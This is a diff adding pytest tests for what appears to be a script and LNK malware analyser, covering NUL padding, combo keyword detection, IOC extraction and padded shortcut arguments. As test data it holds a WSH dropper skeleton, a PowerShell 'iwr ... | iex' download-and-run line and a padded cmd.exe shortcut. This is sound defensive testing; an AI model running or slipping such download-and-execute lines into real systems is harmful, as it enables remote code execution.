@@ -622,3 +622,79 @@ def test_analyze_script_file_corrupt_lnk_returns_list(tmp_path):
 
 def test_analyze_script_file_lnk_missing_file_returns_empty(tmp_path):
     assert analyze_script_file(str(tmp_path / "missing.lnk"), "lnk") == []
+
+
+# --------------------------------------------------------------------------- #
+# Scattered NULs (S-13), URL terminators, LNK deception
+# --------------------------------------------------------------------------- #
+_WSH_DROPPER = (
+    'var x = new ActiveXObject("MSXML2.XMLHTTP");\n'
+    'var s = new ActiveXObject("ADODB.Stream");\n'
+    'var w = new ActiveXObject("WScript.Shell");\n'
+    'w.Run("payload.exe");\n'
+)
+
+
+def _sprinkle_nuls(text: str, every: int) -> bytes:
+    data = bytearray()
+    for index, char in enumerate(text.encode("ascii")):
+        data.append(char)
+        if index % every == every - 1:
+            data.append(0)
+    return bytes(data)
+
+
+@pytest.mark.parametrize("name", ["dropper.js", "dropper"])
+def test_detect_script_type_tolerates_scattered_nuls(tmp_path, name):
+    # ~0.4% NULs (one per 250 bytes) keep a text script on the script route.
+    data = _sprinkle_nuls((_WSH_DROPPER + "// padding line\n") * 40, 250)
+    assert 0 < data.count(0) / len(data) < 0.01
+    assert detect_script_type(_write(tmp_path, name, data)) == "js"
+
+
+def test_detect_script_type_too_many_nuls_is_not_a_script(tmp_path):
+    data = _sprinkle_nuls(_WSH_DROPPER * 20, 20)  # ~5% NULs
+    assert detect_script_type(_write(tmp_path, "dropper.js", data)) is None
+
+
+@pytest.mark.parametrize("name", ["payload.ps1", "payload.js"])
+def test_detect_script_type_random_blob_with_low_nul_ratio_is_not_a_script(tmp_path, name):
+    # Random/encrypted bytes have ~0.39% NULs; the control-char ratio must reject them.
+    data = random.Random(3).randbytes(64 * 1024)
+    assert data.count(0) / len(data) < 0.01
+    assert detect_script_type(_write(tmp_path, name, data)) is None
+
+
+def test_scattered_nuls_cannot_split_combo_keywords(tmp_path):
+    text = _WSH_DROPPER.replace("WScript.Shell", "WScr\x00ipt.Shell").replace(
+        "ADODB.Stream", "ADO\x00DB.Stream"
+    )
+    data = (text + "// padding line to keep the NUL ratio low\n" * 40).encode("ascii")
+    path = _write(tmp_path, "dropper.js", data)
+    assert detect_script_type(path) == "js"
+    findings = analyze_script_file(path, "js")
+    assert ("combo", "Download-Write-Execute") in {(f.kind, f.value) for f in findings}
+
+
+def test_url_is_cut_at_a_pipe():
+    iocs = extract_script_iocs("powershell -c iwr http://203.0.113.9/a.ps1|iex")
+    assert iocs["url"] == ["http://203.0.113.9/a.ps1"]
+
+
+def _deception_kinds(findings):
+    return {(f.kind, f.value) for f in findings if f.kind == "lnk_deception"}
+
+
+def test_lnk_padded_arguments_emit_deception_signal(tmp_path):
+    data = _build_lnk("C:\\Windows\\System32\\cmd.exe", " " * 200 + "/c start calc")
+    findings = analyze_script_file(_write(tmp_path, "x.lnk", data), "lnk")
+    assert _deception_kinds(findings) == {("lnk_deception", "padded arguments")}
+    deception = [f for f in findings if f.kind == "lnk_deception"]
+    assert all(f.confidence == 0.8 and f.address == "" for f in deception)
+
+
+def test_lnk_plain_lolbin_target_has_no_deception_signal(tmp_path):
+    data = _build_lnk("C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe", "-NoLogo")
+    findings = analyze_script_file(_write(tmp_path, "x.lnk", data), "lnk")
+    assert ("lnk_suspicious", "lolbin target") in {(f.kind, f.value) for f in findings}
+    assert _deception_kinds(findings) == set()
